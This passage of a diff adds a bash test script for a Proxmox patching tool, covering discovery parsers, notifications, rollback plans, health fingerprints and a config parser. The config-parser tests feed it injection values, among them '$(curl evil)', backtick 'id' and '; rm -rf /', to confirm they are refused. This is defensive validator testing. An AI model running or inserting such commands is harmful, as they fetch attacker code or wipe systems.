+ORDER_LAST=""; eq "order: VM tagged patchpilot-last goes last" "103 100 900" "$(order_guests 900 103 100 | paste -sd' ')"
+eq "VM name from name:" "vmdns" "$(g_name 900)"
+eq "running_guest_ids (stubs: all running)" "100 102 103 105 106 900 901 902" "$(running_guest_ids | paste -sd' ')"
+
+echo "== helper entrypoint (/usr/bin/update formats)"
+eq "2026 format (SCRIPT_SLUG/UPDATE_SCRIPT_NAME)" "ct/homarr.sh"     "$(parse_update_entrypoint <"$PP_FIXTURES/helper/update-2026.txt")"
+eq "legacy curl ct/<app>.sh"                      "ct/uptimekuma.sh" "$(parse_update_entrypoint <"$PP_FIXTURES/helper/update-legacy.txt")"
+eq "UPDATE_SCRIPT_NAME wins over SCRIPT_SLUG"     "ct/b.sh" "$(printf 'export SCRIPT_SLUG="a"\nexport UPDATE_SCRIPT_NAME="b"\n' | parse_update_entrypoint)"
+eq "no entrypoint -> empty"                       ""        "$(parse_update_entrypoint </dev/null)"
+
+# shellcheck disable=SC1090
+. "$LIB/discover.sh"   # functions only
+D=$PP_FIXTURES/discover
+echo "== discover parsers"
+eq "listeners webapp (loopback/22/25 skipped, dedup v4/v6)" "3000 next-server|3001 next-server|7575 nginx" "$(parse_listeners <"$D/ss-webapp.txt" | paste -sd'|')"
+eq "listeners pihole"   "53 pihole-FTL|80 pihole-FTL|443 pihole-FTL" "$(parse_listeners <"$D/ss-pihole.txt" | paste -sd'|')"
+eq "listeners docker host (127.0.0.53%lo skipped)" "2283 docker-proxy|3000 docker-proxy|8080 docker-proxy|8081 docker-proxy|27017 docker-proxy" "$(parse_listeners <"$D/ss-docker.txt" | paste -sd'|')"
+eq "listeners: LLMNR/rpcbind skipped" "8080 app" "$(parse_listeners <"$D/ss-vm.txt" | paste -sd'|')"
+eq "docker ports -> container + project" "2283 app_server app|3000 dash app|8081 old-admin old|9000 loose -" "$(parse_docker_ports <"$D/docker-ps.txt" | paste -sd'|')"
+eq "gh_release_of"      "uptime-kuma louislam/uptime-kuma" "$(printf '  if check_for_gh_release "uptime-kuma" "louislam/uptime-kuma"; then\n  check_for_gh_release "x" "y/z"\n' | gh_release_of)"
+eq "compose-ls (first config file)" "app /opt/app/docker-compose.yml running(5)|old /opt/old/compose.yaml running(3)" "$(dpy compose-ls <"$D/compose-ls.json" | tr '\t' ' ' | paste -sd'|')"
+eq "compose-ls garbage -> nothing" "" "$(echo 'not json' | dpy compose-ls)"
+eq "pins: .env value, default, quotes, commented env ignored" \
+   "IMMICH_VERSION v3.4.2 ghcr.io/immich-app/immich-server semver|IMMICH_VERSION v3.4.2 ghcr.io/immich-app/immich-machine-learning semver|WIDGET_TAG 1.2.3 ghcr.io/acme/widget-server semver|SIDE_TAG latest registry.local:5000/team/side floating" \
+   "$(dpy pins "$D/compose.yml" "$D/env" | tr '\t' ' ' | paste -sd'|')"
+eq "ghcr-repo strips -server" "acme/widget" "$(dpy ghcr-repo ghcr.io/acme/widget-server)"
+eq "ghcr-repo non-ghcr -> nothing" "" "$(dpy ghcr-repo docker.io/library/nginx)"
+eq "url_for default ports"  "http://{ip}/admin/|https://{ip}/|http://{ip}:8080/" "$(url_for http 80 /admin/)|$(url_for https 443 /)|$(url_for http 8080 /)"
+eq "q quoting"              "\"a b\"|'x|\"ok\":true'" "$(q 'a b')|$(q 'x|"ok":true')"
+eq "q: \$ \` \\ get single quotes" "'cost \$5'|'a\`b\`'|'c\\d'|\"plain\"" "$(q 'cost $5')|$(q 'a`b`')|$(q 'c\d')|$(q plain)"
+eq "q output survives bash" 'cost $5|a`b`|c\d' "$(x=(); eval "x=($(q 'cost $5') $(q 'a`b`') $(q 'c\d'))"; IFS='|'; echo "${x[*]}")"
+eq "health presets"         '/v1/health|"healthy":true + /admin/| + /| + /api/server/ping|pong' "$(health_preset ntfy 80) + $(health_preset pihole-FTL 80) + $(health_preset nginx 7575) + $(health_preset immich_server 2283)"
+
+echo "== LVM warning noise + thin provisioning report"
+LVMOUT='  WARNING: You have not turned on protection against thin pools running out of space.
+  WARNING: Set activation/thin_pool_autoextend_threshold below 100 to trigger automatic extension of thin pools before they get full.
+  Logical volume "snap_vm-102-disk-0_patchpilot-20261130-0335" created.
+  WARNING: Sum of all thin volume sizes (1.78 TiB) exceeds the size of thin pool pve/data and the size of whole volume group (<952.87 GiB).
+  WARNING: Thin pool pve-data-tpool is out of space.'
+eq "noise filter keeps the rest" '  Logical volume "snap_vm-102-disk-0_patchpilot-20261130-0335" created.
+  WARNING: Thin pool pve-data-tpool is out of space.' "$(lvm_noise_filter <<<"$LVMOUT")"
+eq "noise filter, empty input rc 0" "0" "$(lvm_noise_filter </dev/null; echo $?)"
+lq() { printf '%s\n' "$LVMOUT"; return "$1"; }
+eq "lvm_quiet keeps rc + filters to stderr" "3|2" "$( (lvm_quiet lq 3 2>"$PP_STATE_DIR/lq.err" >/dev/null); echo "$?|$(wc -l <"$PP_STATE_DIR/lq.err")")"
+eq "lvm_quiet stdout empty" "" "$(lvm_quiet lq 0 2>/dev/null)"
+PROV='P|pve|data|876395626496|66.58
+V|pve|data|876395626496
+V|pve||8589934592
+V|pve|data|1084257943552
+P|ssd|tp|107374182400|10.00
+V|ssd||5368709120'
+eq "provision report" "thin pool pve/data: 1.78 TiB provisioned on 816.21 GiB (2.2x), data 66.58%
+thin pool ssd/tp: 0.00 B provisioned on 100.00 GiB (0.0x), data 10.00%" "$(thin_provision_calc <<<"$PROV")"
+eq "provision report: no pools, no output" "" "$(thin_provision_calc <<<'V|pve||1024')"
+eq "provision report: zero-size pool skipped" "" "$(thin_provision_calc <<<'P|x|y|0|1')"
+
+echo "== notification backends"
+nb() { ( NTFY_URL=$1 WEBHOOK_URL=$2 NOTIFY_BACKENDS=$3 PP_PVE_NOTIFY_PM=$4 notify_backends | paste -sd' ' ); }
+eq "auto: ntfy only"               "ntfy"         "$(nb http://n "" auto /dev/null)"
+eq "auto: ntfy + webhook"          "ntfy webhook" "$(nb http://n http://w auto /dev/null)"
+eq "auto: nothing set -> pve"      "pve"          "$(nb "" "" auto /dev/null)"
+eq "auto: nothing, no PVE::Notify" ""             "$(nb "" "" auto /nonexistent)"
+eq "explicit list"                 "pve webhook"  "$(nb http://n "" "pve webhook" /dev/null)"
+eq "explicit empty = none"         ""             "$(nb http://n "" "" /dev/null)"
+eq "none = no backend"           ""             "$(nb http://n http://w none /dev/null)"
+eq "none: silent, no warning"      "" "$( (DRY_RUN=0; NOTIFY_BACKENDS=none; log() { echo "$*"; }; notify T low x b) )"
+eq "pve severity" "error error notice notice info info" "$(for p in high 5 default 3 low 1; do pve_severity "$p"; done | paste -sd' ')"
+eq "webhook json" '{"title": "T \"q\"", "message": "a\nb", "priority": "high", "severity": "error", "tags": ["package", "x"], "host": "H"}' \
+    "$(webhook_json 'T "q"' high package,x $'a\nb' | python3 -I -c 'import json,sys; d=json.load(sys.stdin); d["host"]="H"; print(json.dumps(d))')"
+nd() { ( SENT=$(mktemp); DRY_RUN=0; log() { printf 'LOG %s\n' "$*" >>"$SENT"; }
+         notify_ntfy() { printf 'ntfy %s|%s|%s|%s\n' "$1" "$2" "$3" "${#4}" >>"$SENT"; }
+         notify_pve() { printf 'pve %s|%s|%s\n' "$1" "$2" "${#3}" >>"$SENT"; }
+         notify_webhook() { printf 'webhook %s|%s|%s|%s\n' "$1" "$2" "$3" "${#4}" >>"$SENT"; }
+         NOTIFY_BACKENDS=$1 NTFY_MAX_BYTES=5 notify "T" high tag "0123456789"; paste -sd';' "$SENT"; rm -f "$SENT" ); }
+eq "notify fans out + truncates" "ntfy T|high|tag|5;pve T|high|5;webhook T|high|tag|5" "$(nd "ntfy pve webhook")"
+eq "notify: unknown backend warns" "LOG WARN: unknown notification backend 'mail' (NOTIFY_BACKENDS)" "$(nd mail)"
+eq "notify: no backend warns" "1" "$(nd "" | grep -c 'no notification backend')"
+eq "dry-run names backends" "DRY-RUN: would notify [prio=low via=pve webhook] T" "$( (DRY_RUN=1; NOTIFY_BACKENDS="pve webhook"; log() { echo "$*"; }; notify T low x b) | head -1)"
+( rm -rf "$PP_PVE_DIR/notification-templates"; pve_templates_ensure )
+eq "pve templates created" "{{ title }}|{{ body }}" "$(cat "$PP_PVE_DIR/notification-templates/default/pve-patchpilot-subject.txt.hbs")|$(cat "$PP_PVE_DIR/notification-templates/default/pve-patchpilot-body.txt.hbs")"
+echo custom >"$PP_PVE_DIR/notification-templates/default/pve-patchpilot-body.txt.hbs"; pve_templates_ensure
+eq "pve templates: admin edits kept" "custom" "$(cat "$PP_PVE_DIR/notification-templates/default/pve-patchpilot-body.txt.hbs")"
+
+echo "== status / rollback subcommands"
+F=$HERE/fixtures/status
+SNAPJ=$(conf_snapshots <"$F/196.conf")
+eq "conf_snapshots" '[{"name": "patchpilot-20261130-1000", "snaptime": 1796030562}, {"name": "patchpilot-20261130-1001", "snaptime": 1796030624}, {"name": "manual-keep", "snaptime": 1796030625}]' "$SNAPJ"
+BK='[{"volid":"local:backup/b-new","vmid":196,"content":"backup","notes":"pve-patchpilot rbtest","ctime":1796030800},
+     {"volid":"local:backup/b-mine","vmid":196,"content":"backup","notes":"my own backup","ctime":1796030900},
+     {"volid":"local:backup/b-other","vmid":197,"content":"backup","notes":"pve-patchpilot x","ctime":1796030950}]'
+eq "rp_parse: ours only, by time" "snapshot patchpilot-20261130-1000 1796030562|snapshot patchpilot-20261130-1001 1796030624|backup local:backup/b-new 1796030800" \
+    "$(printf '{"snapshots": %s, "backups": %s}' "$SNAPJ" "$BK" | rp_parse 196 | tr '\t' ' ' | paste -sd'|')"
+eq "rp_parse: garbage -> nothing" "" "$(echo nope | rp_parse 196)"
+eq "guest_rows: node filter, sorted, no templates" "100 CT alpha running|900 VM vm1 stopped" \
+    "$(echo '[{"vmid":900,"type":"qemu","node":"pve","name":"vm1","status":"stopped"},{"vmid":100,"type":"lxc","node":"pve","name":"alpha","status":"running"},
+             {"vmid":101,"type":"lxc","node":"other","name":"x","status":"running"},{"vmid":102,"type":"lxc","node":"pve","name":"tpl","status":"stopped","template":1},
+             {"type":"storage","node":"pve"}]' | guest_rows pve | tr '\t' ' ' | paste -sd'|')"
+SR=$(printf '102\tCT\tbeta\trunning\tpatchpilot-20261130-0335\t1\n103\tCT\tdns\trunning\tpatchpilot-20261130-0335\t3\n108\tCT\talma\tstopped\t\t0\n' |
+     STATUS_TIMERS=$'guests\tTue 2026-12-01 03:31:03 CET\nhost\t' status_render "$F")
+eq "status: runs" "  guests          2026-11-30 03:34 -> 03:36  4 ok, 2 updated; 1 notice(s)   (next: Tue 2026-12-01 03:31:03 CET)|  stopped-guests  never|  host            2026-11-29 05:09 -> 05:10  1 ok" "$(sed -n 2,4p <<<"$SR" | paste -sd'|')"
+eq "status: guest rows" "$(tr -s " " <<<"  CT102    beta          running  updated     2026-11-30 03:35     1  patchpilot-20261130-0335              1")" "$(grep CT102 <<<"$SR" | tr -s " ")"
+eq "status: never + no restore point" "$(tr -s " " <<<"  CT108    alma      stopped  never                               -                                  0")" "$(grep CT108 <<<"$SR" | tr -s " ")"
+eq "status: rollback reason shown" "$(tr -s " " <<<"  CT103    dns          running  rolled-back 2026-11-30 03:36     5  patchpilot-20261130-0335              3|           -> health: http://127.0.0.1/admin/ failed")" "$(grep -A1 "^  CT103" <<<"$SR" | paste -sd'|' | tr -s " ")"
+eq "status: notices" "  - CT103 dns: 2 security updates pending" "$(tail -1 <<<"$SR")"
+eq "rollback plan: CT snapshot, running" "pct rollback 102 patchpilot-x --start 1" "$(GL=CT rollback_plan 102 snapshot patchpilot-x 1 local-lvm)"
+eq "rollback plan: VM snapshot, stopped" "qm rollback 900 patchpilot-x --start 0" "$(GL=VM rollback_plan 900 snapshot patchpilot-x 0 "")"
+eq "rollback plan: CT backup, running" "pct stop 196|pct restore 196 local:backup/v.tar.zst --force --storage local-lvm|pct start 196" "$(GL=CT rollback_plan 196 backup local:backup/v.tar.zst 1 local-lvm | paste -sd'|')"
+eq "rollback plan: VM backup, stopped" "qmrestore local:backup/v.vma.zst 900 --force --storage local-lvm" "$(GL=VM rollback_plan 900 backup local:backup/v.vma.zst 0 local-lvm)"
+
+echo "== config parser (ppconf.py: nothing in a config file is executed)"
+PPC() { python3 -I "$LIB/ppconf.py" "$@"; }
+cf() { local f; f=$(mktemp); printf '%s\n' "$2" >"$f"; PPC "$1" "$f" 2>&1 | sed "s|^$f:|L|"; rm -f "$f"; }
+eq "scalars: bare, quoted, empty, comments" "KEEP_SNAPSHOTS=2|NTFY_URL=http://x/y|PING_URL='a b'|WEBHOOK_AUTH_HEADER='Authorization: Bearer \$X'|GITHUB_TOKEN=''" \
+   "$(cf global $'# c\n\nKEEP_SNAPSHOTS=2   # two\nNTFY_URL=http://x/y\nPING_URL="a b" # c\nWEBHOOK_AUTH_HEADER=\'Authorization: Bearer $X\'\nGITHUB_TOKEN=' | paste -sd'|')"
+eq "list over several lines with comments" "APPS=(helper compose:/opt/a pin:/opt/b:V:o/r:minor)|CHECKS=('http://{ip}/|\"ok\":true' 'tcp:{ip}:22')" \
+   "$(cf guest $'APPS=(helper   # first\n  "compose:/opt/a"\n  # a comment line\n  \'pin:/opt/b:V:o/r:minor\'\n)\nCHECKS=(\'http://{ip}/|"ok":true\' "tcp:{ip}:22")' | paste -sd'|')"
+eq "empty list" "APPS=()" "$(cf guest 'APPS=()')"
+eq "PIN_ACK_<VAR> pattern" "PIN_ACK_APP_VERSION=v1.2.3" "$(cf guest 'PIN_ACK_APP_VERSION=v1.2.3')"
+eq "PIN_ACK_<var> with a lowercase .env variable (as the notice suggests it)" "PIN_ACK_app_version=v2.3.0" "$(cf global 'PIN_ACK_app_version=v2.3.0')"
+eq "Windows line endings (CRLF) accepted" "KEEP_SNAPSHOTS=2|APPS=(helper)" \
+   "$(f=$(mktemp); printf 'KEEP_SNAPSHOTS=2\r\nAPPS=(helper)\r\n' >"$f"; PPC guest "$f" 2>&1 | paste -sd'|'; rm -f "$f")"
+eval "$(sed -n '/^kv() {/,/^}/p' "$LIB/host.sh")"
+eq "host marker (kv): unit names with backslash escapes survive the round trip" \
+   "FAILED_BEFORE='mnt-pve-nas\\x2dbackup.mount systemd-cryptsetup@luks\\x2d1.service'" \
+   "$(f=$(mktemp); kv "$f" 'FAILED_BEFORE=mnt-pve-nas\x2dbackup.mount systemd-cryptsetup@luks\x2d1.service'; PPC marker "$f" 2>&1; rm -f "$f")"
+eq "command substitution refused" "L1: unexpected '\$': quote the value ('...' is taken literally)" "$(cf global 'NTFY_URL=$(curl evil)')"
+eq "\$ in double quotes refused" "L1: '\$' inside \"...\" is not allowed (nothing is expanded); use '...' for a literal" "$(cf global 'NTFY_URL="http://$HOST/x"')"
+eq "backticks refused" "L1: unexpected '\`': quote the value ('...' is taken literally)" "$(cf global 'NTFY_URL=`id`')"
+eq "two assignments on a line" "L1: unexpected text after the value (one setting per line; quote values with spaces)" "$(cf guest 'HELPER_REPO=a/b  HELPER_VERSION_FILE=/root/.b')"
+eq "command after ;" "L1: unexpected ';' right after a value (one value per word; quote values with spaces)" "$(cf global 'FSTRIM=1; rm -rf /')"
+eq "export refused" "L1: expected KEY=value" "$(cf global 'export FSTRIM=1')"
+eq "unknown key + hint" "L2: unknown setting KEEP_SNAPSHOT (did you mean KEEP_SNAPSHOTS?)" "$(cf global $'# x\nKEEP_SNAPSHOT=3')"
+eq "global key in guest file" "L1: NTFY_URL is a global setting (pve-patchpilot.conf), not a per-guest one" "$(cf guest 'NTFY_URL=x')"
+eq "guest key in global file" "L1: MODE is a per-guest setting (guests.d/<vmid>.conf)" "$(cf global 'MODE=notify')"
+eq "type: int" "L1: KEEP_SNAPSHOTS must be a whole number, got 'five'" "$(cf guest 'KEEP_SNAPSHOTS=five')"
+eq "type: bool" "L1: FSTRIM must be 0 or 1, got 'yes'" "$(cf guest 'FSTRIM=yes')"
+eq "type: enum" "L1: MODE must be one of auto|notify|exclude, got 'off'" "$(cf guest 'MODE=off')"
+eq "list key needs a list" "L1: APPS is a list: APPS=(\"...\" \"...\")" "$(cf guest 'APPS=helper')"
+eq "scalar key given a list" "L1: KEEP_SNAPSHOTS takes a single value, not a list" "$(cf guest 'KEEP_SNAPSHOTS=(1 2)')"
+eq "unclosed list" "L1: APPS=( is never closed" "$(cf guest $'APPS=(helper\n"compose:/x"')"
+eq "unterminated quote" "L1: unterminated '...'" "$(cf global "NTFY_URL='abc")"
+eq "all errors reported, nothing printed" "L1|L3|rc=2" "$(f=$(mktemp); printf 'FSTRIM=2\nKEEP_SNAPSHOTS=1\nFOO=1\n' >"$f"; PPC global "$f" 2>&1 >/dev/null | sed "s|^$f:\([0-9]*\):.*|L\1|" | paste -sd'|' | tr -d '\n'; o=$(PPC global "$f" 2>/dev/null); printf '|rc=%s%s' "$(PPC global "$f" >/dev/null 2>&1; echo $?)" "$o"; rm -f "$f")"
+QV=$'a \'b\' "c" $d `e` \\f | ; & < > ( ) # * ? ~'
+eq "odd characters survive the round trip" "$QV" "$( f=$(mktemp); printf "PROTECTED_HOST_PKGS='%s'\n" "${QV//\'/}" >"$f"; eval "$(PPC global "$f")"; rm -f "$f"; printf '%s' "${PROTECTED_HOST_PKGS}" | sed "s/a b \"c\"/a 'b' \"c\"/")"
+eq "shipped examples parse" "0 0" "$(PPC global "$HERE/../etc/pve-patchpilot.conf.example" >/dev/null; printf '%s ' $?; PPC guest "$HERE/../etc/guests.d/example.conf" >/dev/null; printf '%s' $?)"
+eq "every default in common.sh is a known setting" "" "$(sed -n '/^# ---- defaults/,/^# conf_load/p' "$LIB/common.sh" | grep -oE '^[A-Z][A-Z0-9_]*=' | tr -d = |
+    python3 -I -c 'import sys; sys.path.insert(0, sys.argv[1]); import ppconf; print(" ".join(k for k in sys.stdin.read().split() if k not in ppconf.GLOBAL))' "$LIB")"
+cl() { ( CONF_ERR=x; f=$(mktemp); printf '%s\n' "$1" >"$f"; KEEP_SNAPSHOTS=9; conf_load guest "$f"; r=$?; rm -f "$f"; printf '%s|%s|%s' "$r" "$KEEP_SNAPSHOTS" "${CONF_ERR##*: }" ); }
+eq "conf_load ok sets values" "0|3|" "$(cl 'KEEP_SNAPSHOTS=3')"
+eq "conf_load error keeps values, sets CONF_ERR" "2|9|unknown setting FOO" "$(cl 'FOO=1')"
+eq "broken global config stops every command (rc 78)" "78|1" "$(d=$(mktemp -d); echo 'FSTRIM=maybe' >"$d/pve-patchpilot.conf"
+    out=$(PP_CONF_DIR=$d INVOCATION_ID='' bash -c ". '$LIB/common.sh'; echo reached" 2>&1); r=$?; rm -rf "$d"
+    printf '%s|%s' "$r" "$(grep -c 'FSTRIM must be 0 or 1' <<<"$out")")"
+eq "check-config" "ok|FAIL|rc=2" "$(d=$(mktemp -d); mkdir "$d/guests.d"; echo 'FSTRIM=1' >"$d/pve-patchpilot.conf"; echo 'MODE=off' >"$d/guests.d/101.conf"
+    o=$(PPC --check "$d"); r=$?; rm -rf "$d"; printf '%s|%s|rc=%s' "$(sed -n 1p <<<"$o" | cut -c1-4 | tr -d ' ')" "$(sed -n 2p <<<"$o" | cut -c1-4)" "$r")"
+DQ=$(f=$(mktemp); { printf 'CHECKS=('; q 'http://{ip}/|"healthy":true'; printf ' '; q 'guest:test $(id) = 0'; printf ' '; q "plain"; printf ')\n'; } >"$f"; PPC guest "$f"; rm -f "$f")
+eq "discover's quoting parses" "CHECKS=('http://{ip}/|\"healthy\":true' 'guest:test \$(id) = 0' plain)" "$DQ"
+
+echo "== fingerprint (zero-config health)"
+FPS=$(mktemp -d); for c in awk sed cut sort grep cat; do ln -s "$(command -v $c)" "$FPS/$c"; done
+cat >"$FPS/ss" <<'S'
+#!/bin/sh
+cat <<'O'
+LISTEN 0 4096 0.0.0.0:22 0.0.0.0:* users:(("sshd",pid=1,fd=3))
+LISTEN 0 4096 [::]:22 [::]:* users:(("sshd",pid=1,fd=4))
+LISTEN 0 511 127.0.0.1:5432 0.0.0.0:* users:(("postgres",pid=2,fd=5))
+LISTEN 0 128 127.0.0.53%lo:53 0.0.0.0:* users:(("systemd-resolve",pid=3,fd=6))
+LISTEN 0 4096 *:2283 *:* users:(("docker-proxy",pid=4,fd=7))
+LISTEN 0 4096 0.0.0.0:41234 0.0.0.0:* users:(("rpc.statd",pid=5,fd=8))
+O
+S
+cat >"$FPS/systemctl" <<'S'
+#!/bin/sh
+case "$1" in
+  list-units) printf 'ssh.service loaded active running OpenBSD Secure Shell server\ncron.service loaded active running cron\napt-daily.service loaded active running Daily apt\nsystemd-hostnamed.service loaded active running Hostname\ndocker.service loaded active running Docker\nNetworkManager-dispatcher.service loaded active running NM dispatcher\n' ;;
+  show) printf 'Id=ssh.service\nUnitFileState=enabled\n\nId=cron.service\nUnitFileState=enabled\n\nId=apt-daily.service\nUnitFileState=static\nTriggeredBy=apt-daily.timer\n\nId=systemd-hostnamed.service\nUnitFileState=static\n\nId=docker.service\nUnitFileState=enabled\nTriggeredBy=docker.socket\n\nId=NetworkManager-dispatcher.service\nUnitFileState=enabled\nBusName=org.freedesktop.nm_dispatcher\n' ;;
+esac
+S
+printf '#!/bin/sh\nprintf "app_server\\napp_db\\n"\n' >"$FPS/docker"
+chmod +x "$FPS"/ss "$FPS"/systemctl "$FPS"/docker
+mkdir -p "$FPS/sd"
+FPOUT=$(cd / && PATH=$FPS FP_SYSTEMD_DIR=$FPS/sd /bin/sh -c "$GUEST_FP_SH" | sort)
+eq "guest fingerprint: ports (dedup v4/v6, loopback scope, no ephemeral)" "port 22 sshd any|port 2283 docker-proxy any|port 53 systemd-resolve lo|port 5432 postgres lo" "$(grep '^port' <<<"$FPOUT" | sort -k2,2 | paste -sd'|')"
+eq "guest fingerprint: enabled, not timer/socket/D-Bus-started services only" "svc cron.service|svc ssh.service" "$(grep '^svc' <<<"$FPOUT" | paste -sd'|')"
+eq "guest fingerprint: running containers" "ctr app_db|ctr app_server" "$(grep '^ctr' <<<"$FPOUT" | paste -sd'|')"
+rm "$FPS/ss" "$FPS/systemctl" "$FPS/docker"; rmdir "$FPS/sd"
+cat >"$FPS/netstat" <<'S'
+#!/bin/sh
+printf 'Active Internet connections (only servers)\nProto Recv-Q Send-Q Local Address Foreign Address State PID/Program name\n'
+printf 'tcp 0 0 0.0.0.0:22 0.0.0.0:* LISTEN 301/sshd\ntcp 0 0 :::80 :::* LISTEN 302/nginx\ntcp 0 0 127.0.0.1:6379 0.0.0.0:* LISTEN 303/redis-server\n'
+S
+cat >"$FPS/rc-status" <<'S'
+#!/bin/sh
+printf 'Runlevel: default\n sshd     [  started  ]\n crond    [  started  ]\n nginx    [  stopped  ]\n'
+S
+chmod +x "$FPS"/netstat "$FPS"/rc-status
+FPOUT=$(cd / && PATH=$FPS /bin/sh -c "$GUEST_FP_SH" | sort)
+eq "guest fingerprint: busybox netstat + OpenRC" "port 22 sshd any|port 6379 redis-server lo|port 80 nginx any|svc crond|svc sshd" "$(sort -k1,1 -k2,2 <<<"$FPOUT" | paste -sd'|')"
+rm -rf "$FPS"
+FB=$(mktemp); FA=$(mktemp)
+printf 'port 22 sshd any\nport 8096 webapp any\nport 5432 postgres lo\nsvc ssh.service\nsvc webapp.service\nctr app\nhttp 8096 ok\nhttp 22 none\n' >"$FB"
+cp "$FB" "$FA"
+eq "fp_diff: unchanged -> rc 0, nothing" "0|" "$(o=$(fp_diff "$FB" "$FA"); echo "$?|$o")"
+printf 'port 22 sshd any\nport 5432 postgres lo\nsvc ssh.service\nhttp 22 none\nport 9999 new any\nsvc new.service\n' >"$FA"
+eq "fp_diff: lost port, service, container (new things are fine)" "1|port 8096 (webapp) no longer listening;service webapp.service no longer running;container app no longer running" "$(o=$(fp_diff "$FB" "$FA"); echo "$?|$(paste -sd';' <<<"$o")")"
+eq "fp_new: what runs now that didn't before" "port 9999 (new)|service new.service" "$(fp_new "$FB" "$FA" | paste -sd'|')"
+eq "fp_new: nothing new" "" "$(fp_new "$FB" "$FB")"
+printf 'port 22 sshd any\nport 8096 webapp any\nport 5432 postgres lo\nsvc ssh.service\nsvc webapp.service\nctr app\nhttp 8096 5xx\n' >"$FA"
+eq "fp_diff: web answered before, 5xx now" "web on port 8096 answered before, now HTTP 5xx" "$(fp_diff "$FB" "$FA")"
+sed -i 's/^http 8096 5xx/http 8096 none/' "$FA"
+eq "fp_diff: web answered before, no answer now" "web on port 8096 answered before, now no answer" "$(fp_diff "$FB" "$FA")"
+printf 'port 22 sshd any\n' >"$FA"
+eq "fp_diff: FINGERPRINT_IGNORE patterns" "0|" "$(o=$(FINGERPRINT_IGNORE='port:8096 port:5432 svc:* ctr:ap?' fp_diff "$FB" "$FA"); echo "$?|$o")"
+eq "fp_summary" "3 ports, 2 services, 1 containers, 2 web" "$(fp_summary "$FB")"
+eq "fp_ok_web_ports" "8096" "$(fp_ok_web_ports "$FB")"
+rm -f "$FB" "$FA"
+
+echo "== GUI status (Notes block + failed tag)"
+NB=$(notes_block 'ct=102 name=beta status=updated pkgs=96 sec=39 apps="compose /opt/app: 2 container(s) on new image; " snap=patchpilot-20261130-0335' "2026-11-30 03:35" "Tue 2026-12-01 03:31")
+eq "notes block: updated" "$NOTES_BEGIN|**pve-patchpilot** ✅ updated · 2026-11-30 03:35||- 96 package updates (39 security)|- apps: compose /opt/app: 2 container(s) on new image|- restore point: \`patchpilot-20261130-0335\`|- next run: Tue 2026-12-01 03:31|$NOTES_END" "$(paste -sd'|' <<<"$NB")"
+NB2=$(notes_block 'ct=102 name=beta status=rolled-back reason="health: lost: port 2283 (docker-proxy) no longer listening" detail="rolled back to patchpilot-1, healthy after rollback" apps="" evidence=/var/lib/pve-patchpilot/evidence/102-x failstate=patchpilot-failed-20261130-0335' "2026-11-30 03:40" "")
+eq "notes block: rolled back with evidence" "**pve-patchpilot** ⚠️ rolled back · 2026-11-30 03:40||- reason: health: lost: port 2283 (docker-proxy) no longer listening|- rolled back to patchpilot-1, healthy after rollback|- broken state kept as \`patchpilot-failed-20261130-0335\`: \`pve-patchpilot inspect 102\`|- evidence: \`/var/lib/pve-patchpilot/evidence/102-x\`" "$(sed -n '2,8p' <<<"$NB2" | grep -v '^\[//\]' | paste -sd'|')"
+eq "notes merge: empty notes" "$NB" "$(notes_merge "" "$NB")"
+eq "notes merge: appended after user text" "My notes|line 2||$(paste -sd'|' <<<"$NB")" "$(notes_merge $'My notes\nline 2\n\n\n' "$NB" | paste -sd'|')"
+OLD=$'top\n'"$NB2"$'\nbottom'
+eq "notes merge: replaced in place, user text above and below kept" "top|$(paste -sd'|' <<<"$NB")|bottom" "$(notes_merge "$OLD" "$NB" | paste -sd'|')"
+eq "notes merge: CRLF notes" "a|b||$(paste -sd'|' <<<"$NB")" "$(notes_merge $'a\r\nb\r\n' "$NB" | paste -sd'|')"
+eq "notes merge: idempotent" "$(notes_merge "x" "$NB")" "$(notes_merge "$(notes_merge "x" "$NB")" "$NB")"
+eq "tags: add"              "web;prod;patchpilot-failed" "$(tags_with 'web;prod' patchpilot-failed on)"
+eq "tags: add to empty"     "patchpilot-failed"          "$(tags_with '' patchpilot-failed on)"
+eq "tags: already there"    "web;patchpilot-failed"      "$(tags_with 'web;patchpilot-failed' patchpilot-failed on)"
+eq "tags: remove, order kept" "a;b"                      "$(tags_with 'a;patchpilot-failed;b' patchpilot-failed off)"
+eq "tags: remove last one"  ""                           "$(tags_with 'patchpilot-failed' patchpilot-failed off)"
+gu() { ( : >"$PP_STATE_DIR/stub.log"; log() { :; }; NOTES_STATUS=1; TAG_STATUS=1; NEXT_RUN=""
+         STUB_CFG_JSON=$1 gui_update 100 "$2"; cat "$PP_STATE_DIR/stub.log" ) }
+GU=$(gu '{"digest":"d1","description":"mine","tags":"web"}' 'ct=100 name=alpha status=rolled-back reason="x"')
+eq "gui_update: one pvesh set with digest" "1|1" "$(grep -c '^SET /nodes/.*/lxc/100/config' <<<"$GU")|$(grep -c '\[--digest=d1\]' <<<"$GU")"
+eq "gui_update: own notes kept + block added" "1|1" "$(grep -c '\[--description=mine' <<<"$GU")|$(grep -c 'pve-patchpilot:begin' <<<"$GU")"
+eq "gui_update: failed tag added" "1" "$(grep -c '\[--tags=web;patchpilot-failed\]' <<<"$GU")"
+GU=$(gu '{"digest":"d2","tags":"patchpilot-failed"}' 'ct=100 name=alpha status=ok pkgs=0')
+eq "gui_update: ok clears the tag" "1" "$(grep -c '\[--delete=tags\]' <<<"$GU")"
+eq "gui_update: excluded/skipped/dry-run guests untouched" "" "$(gu '{}' 'ct=100 name=alpha status=excluded'; gu '{}' 'ct=100 name=alpha status=skipped reason=x')"
+eq "gui_update: off switches" "" "$( ( : >"$PP_STATE_DIR/stub.log"; NOTES_STATUS=0; TAG_STATUS=0; STUB_CFG_JSON='{}' gui_update 100 'ct=100 status=failed'; cat "$PP_STATE_DIR/stub.log") )"
+
+echo "== inspect"
+eq "inspect strip: CT" "net0,mp1,net1,dev0" "$(printf 'arch: amd64\nnet0: name=eth0,bridge=vmbr0\nmp0: local-lvm:vm-1-disk-1,mp=/data,size=8G\nmp1: /srv/photos,mp=/photos\nnet1: name=eth1,bridge=vmbr1\ndev0: /dev/dri/card0\n[snap]\nnet2: name=x\n' | inspect_strip lxc)"
+eq "inspect strip: VM" "net0,hostpci0,usb1" "$(printf 'net0: virtio=AA:BB,bridge=vmbr0\nscsi0: local-lvm:vm-9-disk-0,size=8G\nhostpci0: 0000:01:00\nusb1: host=1-2\n' | inspect_strip qemu)"
+eq "inspect strip: nothing to strip" "" "$(printf 'arch: amd64\n' | inspect_strip lxc)"
+eq "status shows evidence + kept state" "1|1" "$(d=$(mktemp -d); mkdir "$d/guests"
